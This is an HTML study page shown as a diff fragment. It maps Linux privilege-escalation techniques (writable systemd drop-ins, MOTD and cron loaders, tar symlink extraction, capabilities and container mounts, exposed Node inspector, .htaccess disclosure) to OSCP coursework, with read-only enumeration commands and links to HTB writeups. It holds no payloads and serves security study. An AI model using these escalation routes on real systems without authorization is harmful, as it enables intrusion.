+<section class="tech-card" id="writable-systemd-drop-in-and-polkit-restart-rights"><h3>Writable systemd drop-in and Polkit restart rights</h3><div class="tech-tags" aria-label="PEN-200 crosswalk alignment"><span class="tag info" title="PEN-200 13.2: Trails">13.2</span> <span class="tag info" title="PEN-200 13.3: Files">13.3</span> <span class="tag core" title="Study alignment only; does not indicate exam permission">OSCP core overlap</span></div><p><strong>Look for:</strong> Group has write to /etc/systemd/system/&lt;name&gt;.service.d/ and polkit permits restarting a root service.</p><p><strong>Workflow:</strong> Enumerate effective units and drop-in precedence. Determine whether ExecStartPre or EnvironmentFile is trusted from writable locations. In a sandbox, demonstrate loading of a harmless marker before restoring original unit and reloading daemon.</p><p><strong>Verify:</strong> Record systemctl cat output, user/group ACLs, unit effective privileges and audit logs.</p><p><strong>Caveat:</strong> Writable drop-in without permission to reload/restart may not provide execution; hardening options matter.</p><div class="tech-cmd-head">Read-only / diagnostic example — adapt to your lab and installed version</div><pre><code>systemctl cat smbd.service
+systemctl show smbd.service -p FragmentPath -p DropInPaths -p User</code></pre><p class="tech-sources"><strong>Reference:</strong> <a href="https://0xdf.gitlab.io/2026/07/07/htb-abducted.html" rel="noopener noreferrer" target="_blank">writeup</a> · <a href="https://0xdf.gitlab.io/2020/08/15/htb-traceback.html" rel="noopener noreferrer" target="_blank">writeup</a></p></section>
+<section class="tech-card" id="import-loader-entrypoints-facter-lua-cron-and-motd"><h3>Import/loader entrypoints: Facter, Lua, cron and MOTD</h3><div class="tech-tags" aria-label="PEN-200 crosswalk alignment"><span class="tag info" title="PEN-200 13.3: Files">13.3</span> <span class="tag info" title="PEN-200 13.4: Components">13.4</span> <span class="tag info" title="Study alignment only; does not indicate exam permission">OSCP supporting</span></div><p><strong>Look for:</strong> sudo runs extensible interpreter/tool, writable script directories, wildcard-based invocation, login MOTD scripts.</p><p><strong>Workflow:</strong> Check invocation flags and which configuration/script paths are read at elevated privilege. Match filesystem permissions to real execution identity, timing and event trigger. Validate with inert marker scripts, then restore.</p><p><strong>Verify:</strong> Compare file access/execute logs to privilege boundaries and expected schedules.</p><p><strong>Caveat:</strong> Not every distro runs scripts from /etc/update-motd.d the same way; sudo env_reset and secure_path change behavior.</p><div class="tech-cmd-head">Read-only / diagnostic example — adapt to your lab and installed version</div><pre><code>sudo -l
+find /etc/update-motd.d /etc/systemd/system -maxdepth 2 -type f -writable 2&gt;/dev/null</code></pre><p class="tech-sources"><strong>Reference:</strong> <a href="https://0xdf.gitlab.io/2026/06/06/htb-facts.html" rel="noopener noreferrer" target="_blank">writeup</a> · <a href="https://0xdf.gitlab.io/2020/08/15/htb-traceback.html" rel="noopener noreferrer" target="_blank">writeup</a> · <a href="https://0xdf.gitlab.io/2020/08/13/htb-joker.html" rel="noopener noreferrer" target="_blank">writeup</a> · <a href="https://0xdf.gitlab.io/2024/08/10/htb-usage.html" rel="noopener noreferrer" target="_blank">writeup</a> · <a href="https://0xdf.gitlab.io/2020/08/22/htb-magic.html" rel="noopener noreferrer" target="_blank">writeup</a></p></section>
+<section class="tech-card" id="backup-archive-extraction-and-symlink-hazard"><h3>Backup, archive extraction and symlink hazard</h3><div class="tech-tags" aria-label="PEN-200 crosswalk alignment"><span class="tag info" title="PEN-200 13.3: Files">13.3</span> <span class="tag info" title="PEN-200 05.3: Uploads">05.3</span> <span class="tag core" title="Study alignment only; does not indicate exam permission">OSCP core overlap</span></div><p><strong>Look for:</strong> Privileged process unpacks untrusted tar, follows links, or archives directories with wildcard expansion.</p><p><strong>Workflow:</strong> Identify extraction destination and archive member names. Check path traversal, symlink resolution, hard links, tar extraction filters and end-to-end ownership. Test with synthetic files and out-of-tree sentinel paths.</p><p><strong>Verify:</strong> Demonstrate exact overwritten or accessed path in a disposable directory; verify nothing outside test scope changed.</p><p><strong>Caveat:</strong> Python tarfile filters changed in recent Python releases; generic historical payloads may no longer work.</p><div class="tech-cmd-head">Read-only / diagnostic example — adapt to your lab and installed version</div><pre><code>python3 -c "import sys,tarfile; print(sys.version); print(tarfile.data_filter)"
+find . -maxdepth 1 -type l -ls</code></pre><p class="tech-sources"><strong>Reference:</strong> <a href="https://0xdf.gitlab.io/2026/06/27/htb-wingdata.html" rel="noopener noreferrer" target="_blank">writeup</a> · <a href="https://0xdf.gitlab.io/2024/08/10/htb-usage.html" rel="noopener noreferrer" target="_blank">writeup</a> · <a href="https://0xdf.gitlab.io/2022/08/13/htb-retired.html" rel="noopener noreferrer" target="_blank">writeup</a></p></section>
+<section class="tech-card" id="capabilities-and-container-shared-volume-privilege"><h3>Capabilities and container-shared volume privilege</h3><div class="tech-tags" aria-label="PEN-200 crosswalk alignment"><span class="tag info" title="PEN-200 13.4: Components">13.4</span> <span class="tag info" title="PEN-200 20.3: Internal access">20.3</span> <span class="tag info" title="Study alignment only; does not indicate exam permission">OSCP supporting</span></div><p><strong>Look for:</strong> getcap output contains DAC overrides, container has privileged mount or shared host volume, Docker socket visible.</p><p><strong>Workflow:</strong> Map process effective capabilities, mount namespace and host bindings. Verify which objects are accessible across boundary and whether user namespaces constrain privileges. Use an inert host-owned marker in lab.</p><p><strong>Verify:</strong> Correlate container ID, mount source, /proc/self/mountinfo, UID map and file owner.</p><p><strong>Caveat:</strong> CAP_DAC_READ_SEARCH and CAP_DAC_OVERRIDE differ; don’t assume capabilities imply full root.</p><div class="tech-cmd-head">Read-only / diagnostic example — adapt to your lab and installed version</div><pre><code>getcap -r /usr /opt 2&gt;/dev/null
+cat /proc/self/uid_map
+cat /proc/self/mountinfo | head -30</code></pre><p class="tech-sources"><strong>Reference:</strong> <a href="https://0xdf.gitlab.io/2022/08/27/htb-talkative.html" rel="noopener noreferrer" target="_blank">writeup</a> · <a href="https://0xdf.gitlab.io/2021/10/02/htb-cap.html" rel="noopener noreferrer" target="_blank">writeup</a> · <a href="https://0xdf.gitlab.io/2025/09/16/htb-forgotten.html" rel="noopener noreferrer" target="_blank">writeup</a> · <a href="https://0xdf.gitlab.io/2026/08/01/htb-kobold.html" rel="noopener noreferrer" target="_blank">writeup</a></p></section>
+<section class="tech-card" id="node-inspector-exposed-via-localhost-or-tunnel"><h3>Node inspector exposed via localhost or tunnel</h3><div class="tech-tags" aria-label="PEN-200 crosswalk alignment"><span class="tag info" title="PEN-200 14.1: Forwarding · Socat">14.1</span> <span class="tag info" title="PEN-200 05.4: Commands">05.4</span> <span class="tag advanced" title="Study alignment only; does not indicate exam permission">Beyond OSCP core</span></div><p><strong>Look for:</strong> Node launched with --inspect, port 9229/9222 bound to loopback, higher-privileged process.</p><p><strong>Workflow:</strong> Enumerate listeners, process args and access controls. Confirm debugger only listens on loopback; test benign inspect query with local namespace or a scoped tunnel. Review why interactive debugging allows process-level code evaluation.</p><p><strong>Verify:</strong> Verify owner UID, actual socket bind address, protocol endpoints and whether a token/auth gate exists.</p><p><strong>Caveat:</strong> Debugger APIs expose high privilege if accessible; avoid forwarding to a public interface.</p><div class="tech-cmd-head">Read-only / diagnostic example — adapt to your lab and installed version</div><pre><code>ps auxww | grep -E -- "--inspect|node" | head
+ss -lntp 2&gt;/dev/null | grep -E ":922[29]" || true</code></pre><p class="tech-sources"><strong>Reference:</strong> <a href="https://0xdf.gitlab.io/2026/10/03/htb-reactor.html" rel="noopener noreferrer" target="_blank">writeup</a></p></section>
+<section class="tech-card" id="file-disclosure-through-apache-per-directory-config"><h3>File disclosure through Apache per-directory config</h3><div class="tech-tags" aria-label="PEN-200 crosswalk alignment"><span class="tag info" title="PEN-200 13.3: Files">13.3</span> <span class="tag info" title="PEN-200 04.3: Surface">04.3</span> <span class="tag info" title="Study alignment only; does not indicate exam permission">OSCP supporting</span></div><p><strong>Look for:</strong> Writable .htaccess or hosting directory served by Apache; AllowOverride enabled.</p><p><strong>Workflow:</strong> Review server and per-directory overrides, symbolic link rules and rewrite/alias interactions. Reproduce with a harmless local test file to identify whether a request reaches files outside the intended webroot.</p><p><strong>Verify:</strong> Compare Apache config effective directory block, 403/404 behavior and file read result.</p><p><strong>Caveat:</strong> AllowOverride None disables .htaccess evaluation. Server modules and directory ACLs vary.</p><div class="tech-cmd-head">Read-only / diagnostic example — adapt to your lab and installed version</div><pre><code>apache2ctl -M 2&gt;/dev/null | head -30
+find /var/www -name .htaccess -type f -print 2&gt;/dev/null</code></pre><p class="tech-sources"><strong>Reference:</strong> <a href="https://0xdf.gitlab.io/2025/08/12/htb-zero.html" rel="noopener noreferrer" target="_blank">writeup</a></p></section></section>
+<section class="task-card-section" id="expanded-privilege-routes"><h2>Expanded privilege and GPO workflows</h2><p><a href="windows-privilege-playbooks.html">Eight high-value privilege decision playbooks</a> · <a href="windows-token-context.html">Tokens, logon rights and effective permissions</a> · <a href="gpo-control-impact.html">GPO control to impact</a> · <a href="windows-privilege-failures.html">Privilege / RunasCs error recovery</a></p></section></main>
+<script src="resilience.js"></script><script src="storage.js"></script>
+<script src="scope.js"></script>
+<script>
+const q=document.getElementById('q'),tal=document.getElementById('tal'),none=document.getElementById('none');
+const subs=[...document.querySelectorAll('.sub')],secs=[...document.querySelectorAll('section')];
+function render(){const t=q.value.trim().toLowerCase();let vis=0;subs.forEach(s=>{const show=!t||s.textContent.toLowerCase().includes(t);s.classList.toggle('hide',!show);if(show)vis++});secs.forEach(sec=>{const any=[...sec.querySelectorAll('.sub')].some(s=>!s.classList.contains('hide'));sec.classList.toggle('hide',!any)});window.__filterReveal?.(Boolean(t),subs.filter(s=>!s.classList.contains('hide')));none.classList.toggle('hide',vis>0);tal.innerHTML=`<b>${vis}</b> of <b>${subs.length}</b> blocks`;}
+q.addEventListener('input',render);render();
+</script>
+<a aria-label="Back to page start" class="back-top" href="#main-content">↑ Page start</a>
+<script src="sitemap.js"></script><script src="study-registry.js"></script><script src="study-core.js"></script><script src="study-modes.js"></script><script src="study-index.js"></script><script src="navigation.js"></script><script src="interface-enhancements.js"></script><script src="study-progress.js"></script><script src="copy.js"></script><script src="fill.js"></script><script src="collapse.js"></script><script src="codeface.js"></script>
+</body></html>
